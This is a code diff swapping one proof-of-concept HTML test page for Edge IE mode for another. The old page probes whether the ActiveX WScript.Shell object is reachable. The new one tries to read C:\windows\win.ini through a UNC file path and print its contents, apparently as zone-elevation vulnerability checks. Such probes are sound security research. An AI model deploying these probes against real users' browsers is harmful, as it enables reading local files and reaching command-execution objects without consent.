@@ -1,25 +1,23 @@
-   <!DOCTYPE html>
-   <html>
-   <head>
-       <meta http-equiv="X-UA-Compatible" content="IE=11">
-       <title>Edge IE Mode PoC</title>
-   </head>
-   <body>
-       <h1>Testing IE Mode COM Objects</h1>
-       <button onclick="testActiveX()">Test WScript.Shell</button>
-       <div id="result1"></div>
-       
-       <script>
-           function testActiveX() {
-               try {
-                   var shell = new ActiveXObject("WScript.Shell");
-                   document.getElementById('result1').innerHTML = 
-                       '<p style="color:red">⚠️ VULNERABLE: WScript.Shell accessible!</p>';
-               } catch (e) {
-                   document.getElementById('result1').innerHTML = 
-                       '<p style="color:green">✓ Blocked: ' + e.message + '</p>';
-               }
-           }
-       </script>
-   </body>
-   </html>
+<!DOCTYPE html>
+<html>
+<head>
+    <meta http-equiv="X-UA-Compatible" content="IE=11">
+</head>
+<body>
+    <h1>Zone Elevation Test - UNC Path</h1>
+    <script>
+        // محاولة الوصول عبر UNC path (قد يُصنف كـ Intranet)
+        try {
+            var xhr = new XMLHttpRequest();
+            xhr.open("GET", "file://\\\\127.0.0.1\\c$\\windows\\win.ini", false);
+            xhr.send();
+            if (xhr.status === 200) {
+                document.write("<p style='color:red'>VULNERABLE: Local file access via UNC!</p>");
+                document.write("<pre>" + xhr.responseText + "</pre>");
+            }
+        } catch (e) {
+            document.write("<p>UNC blocked: " + e.message + "</p>");
+        }
+    </script>
+</body>
+</html>
